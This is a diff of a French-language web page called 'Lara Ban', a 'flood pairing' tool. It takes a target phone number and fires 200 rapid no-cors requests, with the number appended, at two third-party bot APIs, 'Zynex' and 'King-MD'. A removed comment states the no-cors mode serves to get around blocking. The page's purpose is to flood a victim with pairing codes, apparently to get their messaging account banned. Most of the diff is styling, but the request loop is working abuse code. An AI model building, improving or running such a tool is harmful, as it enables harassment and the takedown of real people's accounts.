@@ -3,25 +3,27 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>LARA BAN // TERMINAL</title>
+    <title>Lara Ban - System Override</title>
     <style>
-        @import url('https://fonts.googleapis.com/css2?family=VT323&display=swap');
+        @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap');
 
         body {
             background-color: #020202;
-            color: #aaffaa; /* Vert terminal par défaut */
-            font-family: 'VT323', monospace;
-            margin: 0;
-            padding: 0;
+            color: #00ff00;
+            font-family: 'Share Tech Mono', monospace;
             display: flex;
-            justify-content: center;
+            flex-direction: column;
             align-items: center;
+            justify-content: center;
             min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+            box-sizing: border-box;
             overflow-x: hidden;
             position: relative;
         }
 
-        /* Effet CRT (Scanline) */
+        /* Effet de scan rétro */
         body::before {
             content: " ";
             display: block;
@@ -37,182 +39,224 @@
         }
 
         .container {
-            width: 90%;
-            max-width: 700px;
-            border: 2px solid #ff00ff;
-            box-shadow: 0 0 20px #ff00ff, inset 0 0 20px #ff00ff;
-            background: #050505;
-            padding: 20px;
-            position: relative;
-            z-index: 1;
-        }
-
-        h1 {
+            width: 100%;
+            max-width: 500px;
             text-align: center;
-            font-size: 3.5rem;
-            margin: 10px 0;
-            color: #ffffff;
-            text-shadow: 2px 2px 0px #ff00ff, -2px -2px 0px #00ffff;
+            z-index: 3;
+            border: 1px solid #333;
+            padding: 20px;
+            box-shadow: 0 0 20px rgba(0, 255, 0, 0.1);
+            background: rgba(0, 0, 0, 0.8);
+        }
+
+        /* Animation Glitch pour le titre */
+        h1 {
+            font-size: 3rem;
+            margin-bottom: 5px;
+            color: #fff;
+            text-transform: uppercase;
             letter-spacing: 5px;
-            animation: glitch 1s infinite;
+            position: relative;
+            animation: glitch-skew 1s infinite linear alternate-reverse;
         }
 
-        @keyframes glitch {
-            0% { transform: skew(0deg); }
-            20% { transform: skew(-2deg); }
-            40% { transform: skew(2deg); }
-            60% { transform: skew(-1deg); }
-            80% { transform: skew(1deg); }
-            100% { transform: skew(0deg); }
+        h1::before, h1::after {
+            content: attr(data-text);
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #020202;
         }
 
-        .input-area {
+        h1::before {
+            left: 2px;
+            text-shadow: -1px 0 #ff00ff;
+            clip: rect(44px, 450px, 56px, 0);
+            animation: glitch-anim 5s infinite linear alternate-reverse;
+        }
+
+        h1::after {
+            left: -2px;
+            text-shadow: -1px 0 #00ff00;
+            clip: rect(44px, 450px, 56px, 0);
+            animation: glitch-anim2 2.5s infinite linear alternate-reverse;
+        }
+
+        @keyframes glitch-anim {
+            0% { clip: rect(12px, 9999px, 32px, 0); }
+            20% { clip: rect(64px, 9999px, 12px, 0); }
+            40% { clip: rect(22px, 9999px, 86px, 0); }
+            60% { clip: rect(76px, 9999px, 12px, 0); }
+            80% { clip: rect(12px, 9999px, 64px, 0); }
+            100% { clip: rect(86px, 9999px, 32px, 0); }
+        }
+
+        @keyframes glitch-anim2 {
+            0% { clip: rect(65px, 9999px, 100px, 0); }
+            20% { clip: rect(12px, 9999px, 44px, 0); }
+            40% { clip: rect(88px, 9999px, 12px, 0); }
+            60% { clip: rect(32px, 9999px, 66px, 0); }
+            80% { clip: rect(12px, 9999px, 44px, 0); }
+            100% { clip: rect(12px, 9999px, 65px, 0); }
+        }
+
+        p.subtitle {
+            color: #ff00ff;
+            margin-top: 0;
+            margin-bottom: 25px;
+            font-size: 0.8rem;
+            text-shadow: 0 0 5px #ff00ff;
+        }
+
+        .input-group {
             display: flex;
-            gap: 10px;
+            flex-direction: column;
+            gap: 15px;
             margin-bottom: 20px;
-            flex-wrap: wrap;
         }
 
         input[type="text"] {
-            flex: 1;
-            background: #000;
-            border: 1px solid #555;
-            color: #fff;
+            background-color: #0a0a0a;
+            border: 1px solid #00ff00;
+            color: #00ff00;
             padding: 15px;
-            font-family: 'VT323', monospace;
-            font-size: 1.5rem;
+            font-family: 'Share Tech Mono', monospace;
+            font-size: 1.2rem;
+            text-align: center;
             outline: none;
-            box-shadow: inset 0 0 10px #000;
+            transition: all 0.3s ease;
+            box-shadow: 0 0 5px #00ff00 inset;
         }
 
         input[type="text"]:focus {
             border-color: #ff00ff;
-            box-shadow: 0 0 10px #ff00ff;
+            box-shadow: 0 0 15px #ff00ff inset;
+            color: #fff;
         }
 
         button {
-            background: #000;
+            background-color: #000;
             color: #ff00ff;
-            border: 2px solid #ff00ff;
+            border: 1px solid #ff00ff;
             padding: 15px 30px;
-            font-family: 'VT323', monospace;
-            font-size: 1.5rem;
+            font-family: 'Share Tech Mono', monospace;
+            font-size: 1.2rem;
             cursor: pointer;
+            font-weight: bold;
             text-transform: uppercase;
-            transition: all 0.2s;
-            box-shadow: 0 0 5px #ff00ff;
+            letter-spacing: 2px;
+            transition: all 0.3s ease;
+            box-shadow: 0 0 10px #ff00ff;
+            position: relative;
+            overflow: hidden;
         }
 
         button:hover {
-            background: #ff00ff;
+            background-color: #ff00ff;
             color: #000;
             box-shadow: 0 0 20px #ff00ff;
         }
 
         button:disabled {
-            opacity: 0.5;
+            background-color: #111;
+            border-color: #555;
+            color: #555;
             cursor: not-allowed;
+            box-shadow: none;
         }
-
-        /* Zone du Terminal Logs */
-        .terminal-window {
-            height: 250px;
-            background: #000;
-            border: 1px solid #333;
-            padding: 10px;
-            overflow-y: auto;
-            font-size: 1.1rem;
-            margin-bottom: 20px;
-            box-shadow: inset 0 0 10px #000;
-            display: flex;
-            flex-direction: column-reverse; /* Les nouveaux logs en bas */
-        }
-
-        .log-entry {
-            margin: 2px 0;
-            word-break: break-all;
-        }
-
-        .success { color: #00ff00; }
-        .error { color: #ff0000; }
-        .info { color: #00ffff; }
 
         /* Barre de progression */
         .progress-container {
             width: 100%;
-            background: #111;
-            height: 20px;
-            border: 1px solid #555;
-            margin-bottom: 10px;
+            background-color: #111;
+            height: 10px;
+            margin-top: 15px;
+            border: 1px solid #333;
             position: relative;
         }
 
         .progress-bar {
             height: 100%;
-            background: linear-gradient(90deg, #ff00ff, #00ffff);
+            background-color: #00ff00;
             width: 0%;
-            transition: width 0.1s linear;
-            box-shadow: 0 0 10px #ff00ff;
+            transition: width 0.2s ease;
+            box-shadow: 0 0 10px #00ff00;
         }
 
-        .stats {
-            display: flex;
-            justify-content: space-between;
-            font-size: 1.2rem;
-            color: #aaa;
+        .counter {
+            margin-top: 5px;
+            font-size: 0.9rem;
+            color: #fff;
         }
+
+        /* Terminal Log */
+        .terminal-log {
+            background-color: #000;
+            border: 1px solid #333;
+            height: 180px;
+            overflow-y: auto;
+            text-align: left;
+            padding: 10px;
+            font-size: 0.75rem;
+            color: #ccc;
+            margin-top: 10px;
+            border-radius: 2px;
+            box-shadow: inset 0 0 10px #000;
+            font-family: 'Share Tech Mono', monospace;
+        }
+
+        .log-line {
+            margin: 2px 0;
+            word-break: break-all;
+        }
+
+        .success { color: #00ff00; text-shadow: 0 0 2px #00ff00; }
+        .error { color: #ff0000; text-shadow: 0 0 2px #ff0000; }
+        .info { color: #00ffff; }
+        .system { color: #ff00ff; }
 
         footer {
-            text-align: center;
             margin-top: 20px;
-            font-size: 1rem;
+            font-size: 0.7rem;
             color: #555;
-            border-top: 1px solid #333;
-            padding-top: 10px;
+            text-shadow: none;
         }
 
         /* Scrollbar custom */
         ::-webkit-scrollbar { width: 5px; }
         ::-webkit-scrollbar-track { background: #000; }
         ::-webkit-scrollbar-thumb { background: #ff00ff; }
-
     </style>
 </head>
 <body>
 
     <div class="container">
-        <h1>LARA BAN</h1>
-        
-        <div style="text-align: center; color: #ff00ff; margin-bottom: 20px;">
-            SYSTEME DE FLOOD PAIRING // V2.0
-        </div>
+        <h1 class="pulse" data-text="LARA BAN">LARA BAN</h1>
+        <p class="subtitle">SYSTEME DE FLOOD PAIRING // V3.0</p>
 
-        <div class="input-area">
-            <input type="text" id="phoneNumber" placeholder="NUMERO CIBLE (Ex: 22507...)" autocomplete="off">
-            <button id="banBtn" onclick="startBan()">INITIER BANN</button>
-        </div>
-
-        <div class="stats">
-            <span id="statusText">PRÊT</span>
-            <span id="counterText">0 / 200</span>
+        <div class="input-group">
+            <input type="text" id="phoneNumber" placeholder="Ex: 33612345678" autocomplete="off">
+            <button id="banBtn" onclick="startBan()">LANCER LE FLOOD</button>
         </div>
 
         <div class="progress-container">
             <div class="progress-bar" id="progressBar"></div>
         </div>
+        <div class="counter" id="counterText">0 / 200</div>
 
-        <div class="terminal-window" id="terminalLogs">
-            <div class="log-entry info">[SYSTEM] Prêt à recevoir des cibles...</div>
-            <div class="log-entry info">[API] Connexion aux serveurs Zynex & King-MD...</div>
-        </div>
-
-        <footer>
-            Create By Klaus Dev
-        </footer>
+        <div class="terminal-log" id="consoleLog"></div>
     </div>
+
+    <footer>
+        Create By Klaus Dev
+    </footer>
 
     <script>
         const logBox = document.getElementById('consoleLog');
+        const progressBar = document.getElementById('progressBar');
+        const counterText = document.getElementById('counterText');
 
         function addLog(message, type = 'info') {
             const line = document.createElement('div');
@@ -225,7 +269,6 @@
 
         async function startBan() {
             let phoneInput = document.getElementById('phoneNumber').value.trim();
-            // Nettoyage du numéro : on garde juste les chiffres
             phoneInput = phoneInput.replace(/\D/g, '');
             
             const btn = document.getElementById('banBtn');
@@ -239,17 +282,15 @@
             btn.innerText = "FLOOD EN COURS...";
             logBox.innerHTML = "";
             
-            addLog(`Connexion aux serveurs Zynex & King-MD...`, 'info');
+            addLog(`Connexion aux serveurs Zynex & King-MD...`, 'system');
             addLog(`Cible verrouillée : +${phoneInput}`, 'info');
             addLog(`Ouverture des ports...`, 'info');
 
             const totalCodes = 200;
             let sentCount = 0;
 
-            // Méthode améliorée : on utilise fetch avec mode 'no-cors' pour contourner les blocages
             const sendRequest = async (url) => {
                 try {
-                    // On ajoute le paramètre number si l'API le supporte, sinon on ouvre la page
                     await fetch(url + phoneInput, { method: 'GET', mode: 'no-cors' });
                     return true;
                 } catch (e) {
@@ -266,18 +307,22 @@
                 if (res1) {
                     addLog(`API ZYNEX: ✅ Requête envoyée`, 'success');
                 } else {
-                    addLog(`API ZYNEX: ⚠️ Timeout`, 'error');
+                    addLog(`API ZYNEX: ❌ Échoué`, 'error');
                 }
 
                 if (res2) {
                     addLog(`API KING: ✅ Requête envoyée`, 'success');
                 } else {
-                    addLog(`API KING: ⚠️ Timeout`, 'error');
+                    addLog(`API KING: ❌ Échoué`, 'error');
                 }
 
                 sentCount += 2;
                 
-                // Délai très court pour rester rapide mais stable
+                // Mise à jour de la barre de progression
+                const percentage = (sentCount / totalCodes) * 100;
+                progressBar.style.width = `${percentage}%`;
+                counterText.innerText = `${sentCount} / ${totalCodes}`;
+                
                 await new Promise(r => setTimeout(r, 50));
             }
 
